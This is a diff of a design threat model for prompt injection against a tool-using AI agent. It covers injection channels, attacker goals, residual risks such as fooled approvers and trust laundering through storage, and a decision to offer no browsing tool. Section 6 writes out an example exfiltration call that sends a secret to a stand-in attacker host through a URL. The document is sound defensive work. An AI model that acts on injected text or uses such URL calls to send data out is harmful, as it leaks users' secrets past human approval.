@@ -1,6 +1,6 @@
 # Threat Model: Prompt Injection (v2)
 
-Status: v2 draft 1, framing. No v2 code exists yet. This document extends [`../THREAT_MODEL.md`](../THREAT_MODEL.md) (v1.6, unchanged); everything there still holds, ADV3 included. "v1.3" is the release this branch starts from.
+Status: v2 draft 2. Option D of [`PROVENANCE_DESIGN.md`](PROVENANCE_DESIGN.md) was chosen on 2026-12-18. This document extends [`../THREAT_MODEL.md`](../THREAT_MODEL.md) (v1.6, unchanged); everything there still holds, ADV3 included. "v1.3" is the release this branch starts from.
 
 **Naming.** The attacker goals of this document are `G1`–`G4`. The v1 threat model already uses `G1`–`G7` for its *security* goals; these are always written `v1-G1`–`v1-G7` here.
 
@@ -23,7 +23,7 @@ The model is **honest but gullible**: it has no goal of its own, but it may foll
 | Channel | In the reference environment | Trust label (v1.3) |
 |---|---|---|
 | E-mail | `read_inbox`: sender, subject, body | Per message, from the real sender domain |
-| Web | A page saved as a document of external origin, read with `read_document`. There is no browsing tool (§6) | `external` |
+| Web | **External documents only**: a page saved as a document of external origin, read with `read_document`. There is no browsing tool, so no URL can carry data out (§6) | `external` |
 | Document | `read_document` on a vendor or partner file | `external` |
 | Tool output | Text in a field nobody thinks of as content, such as a document title returned by `list_documents` | Per item |
 
@@ -116,12 +116,12 @@ A v2 guarantee is always of this form: *the call does not execute without a sign
 ## 5. Residual risks, whichever option is chosen
 
 - **The approver is fooled.** The attacker's text is written to look routine. v2 can show a better origin for each argument; it cannot make the decision wise.
-- **Free-text content** sent to a recipient the user did name (§4).
+- **Free-text content** sent to a recipient the user did name (§4). **Known limitation, and a regression against v1.3**: with an approver that rejects every tainted request, v1.3 refuses that e-mail; v2 does not flag it. No copy detection is built. Task V09 measures it.
 - **Delegated values**: the user asks the agent to act on what an external message says, and the message lies.
 - **Laundering through storage.** A session that read hostile text writes it into an internal document; a later session reads it as trusted. This is a v1 non-guarantee and stays open across sessions. Inside one session, a v2 option must not let a value become trusted by being written and read back.
 - **Wrong trust labels** (H5) and text in directory names: contact and account names are shown to the model in the first message. They are assumed not hostile, and a v2 rule must not treat a name in the directory as a user instruction.
 - **Denial of service.** An injection can make the agent waste its pending-approval slots, or refuse to work. Nothing unauthorized executes, but the user's task fails. It is measured as utility under attack.
 
-## 6. Design constraint: no tool with a free-form destination
+## 6. Decision: the web channel is external documents, with no browsing tool
 
-A browsing tool taking a URL would be an R0 tool with a free-text argument, sent to a host the attacker may own: `fetch("https://evil.example/?d=<secret>")`. That is G3 through a read, which no approval sees. The v1 tool set has no such argument, and v2 keeps it that way: web pages enter as external documents. Adding a real browsing tool would require a destination allow-list first.
+Decided on 2026-12-18. The reason is exfiltration through URLs. A browsing tool taking a URL would be an R0 tool with a free-text argument, sent to a host the attacker may own: `fetch("https://evil.example/?d=<secret>")`. That is G3 through a read, which no approval sees. The v1 tool set has no such argument, and v2 keeps it that way: web pages enter as external documents. Adding a real browsing tool would require a destination allow-list first.
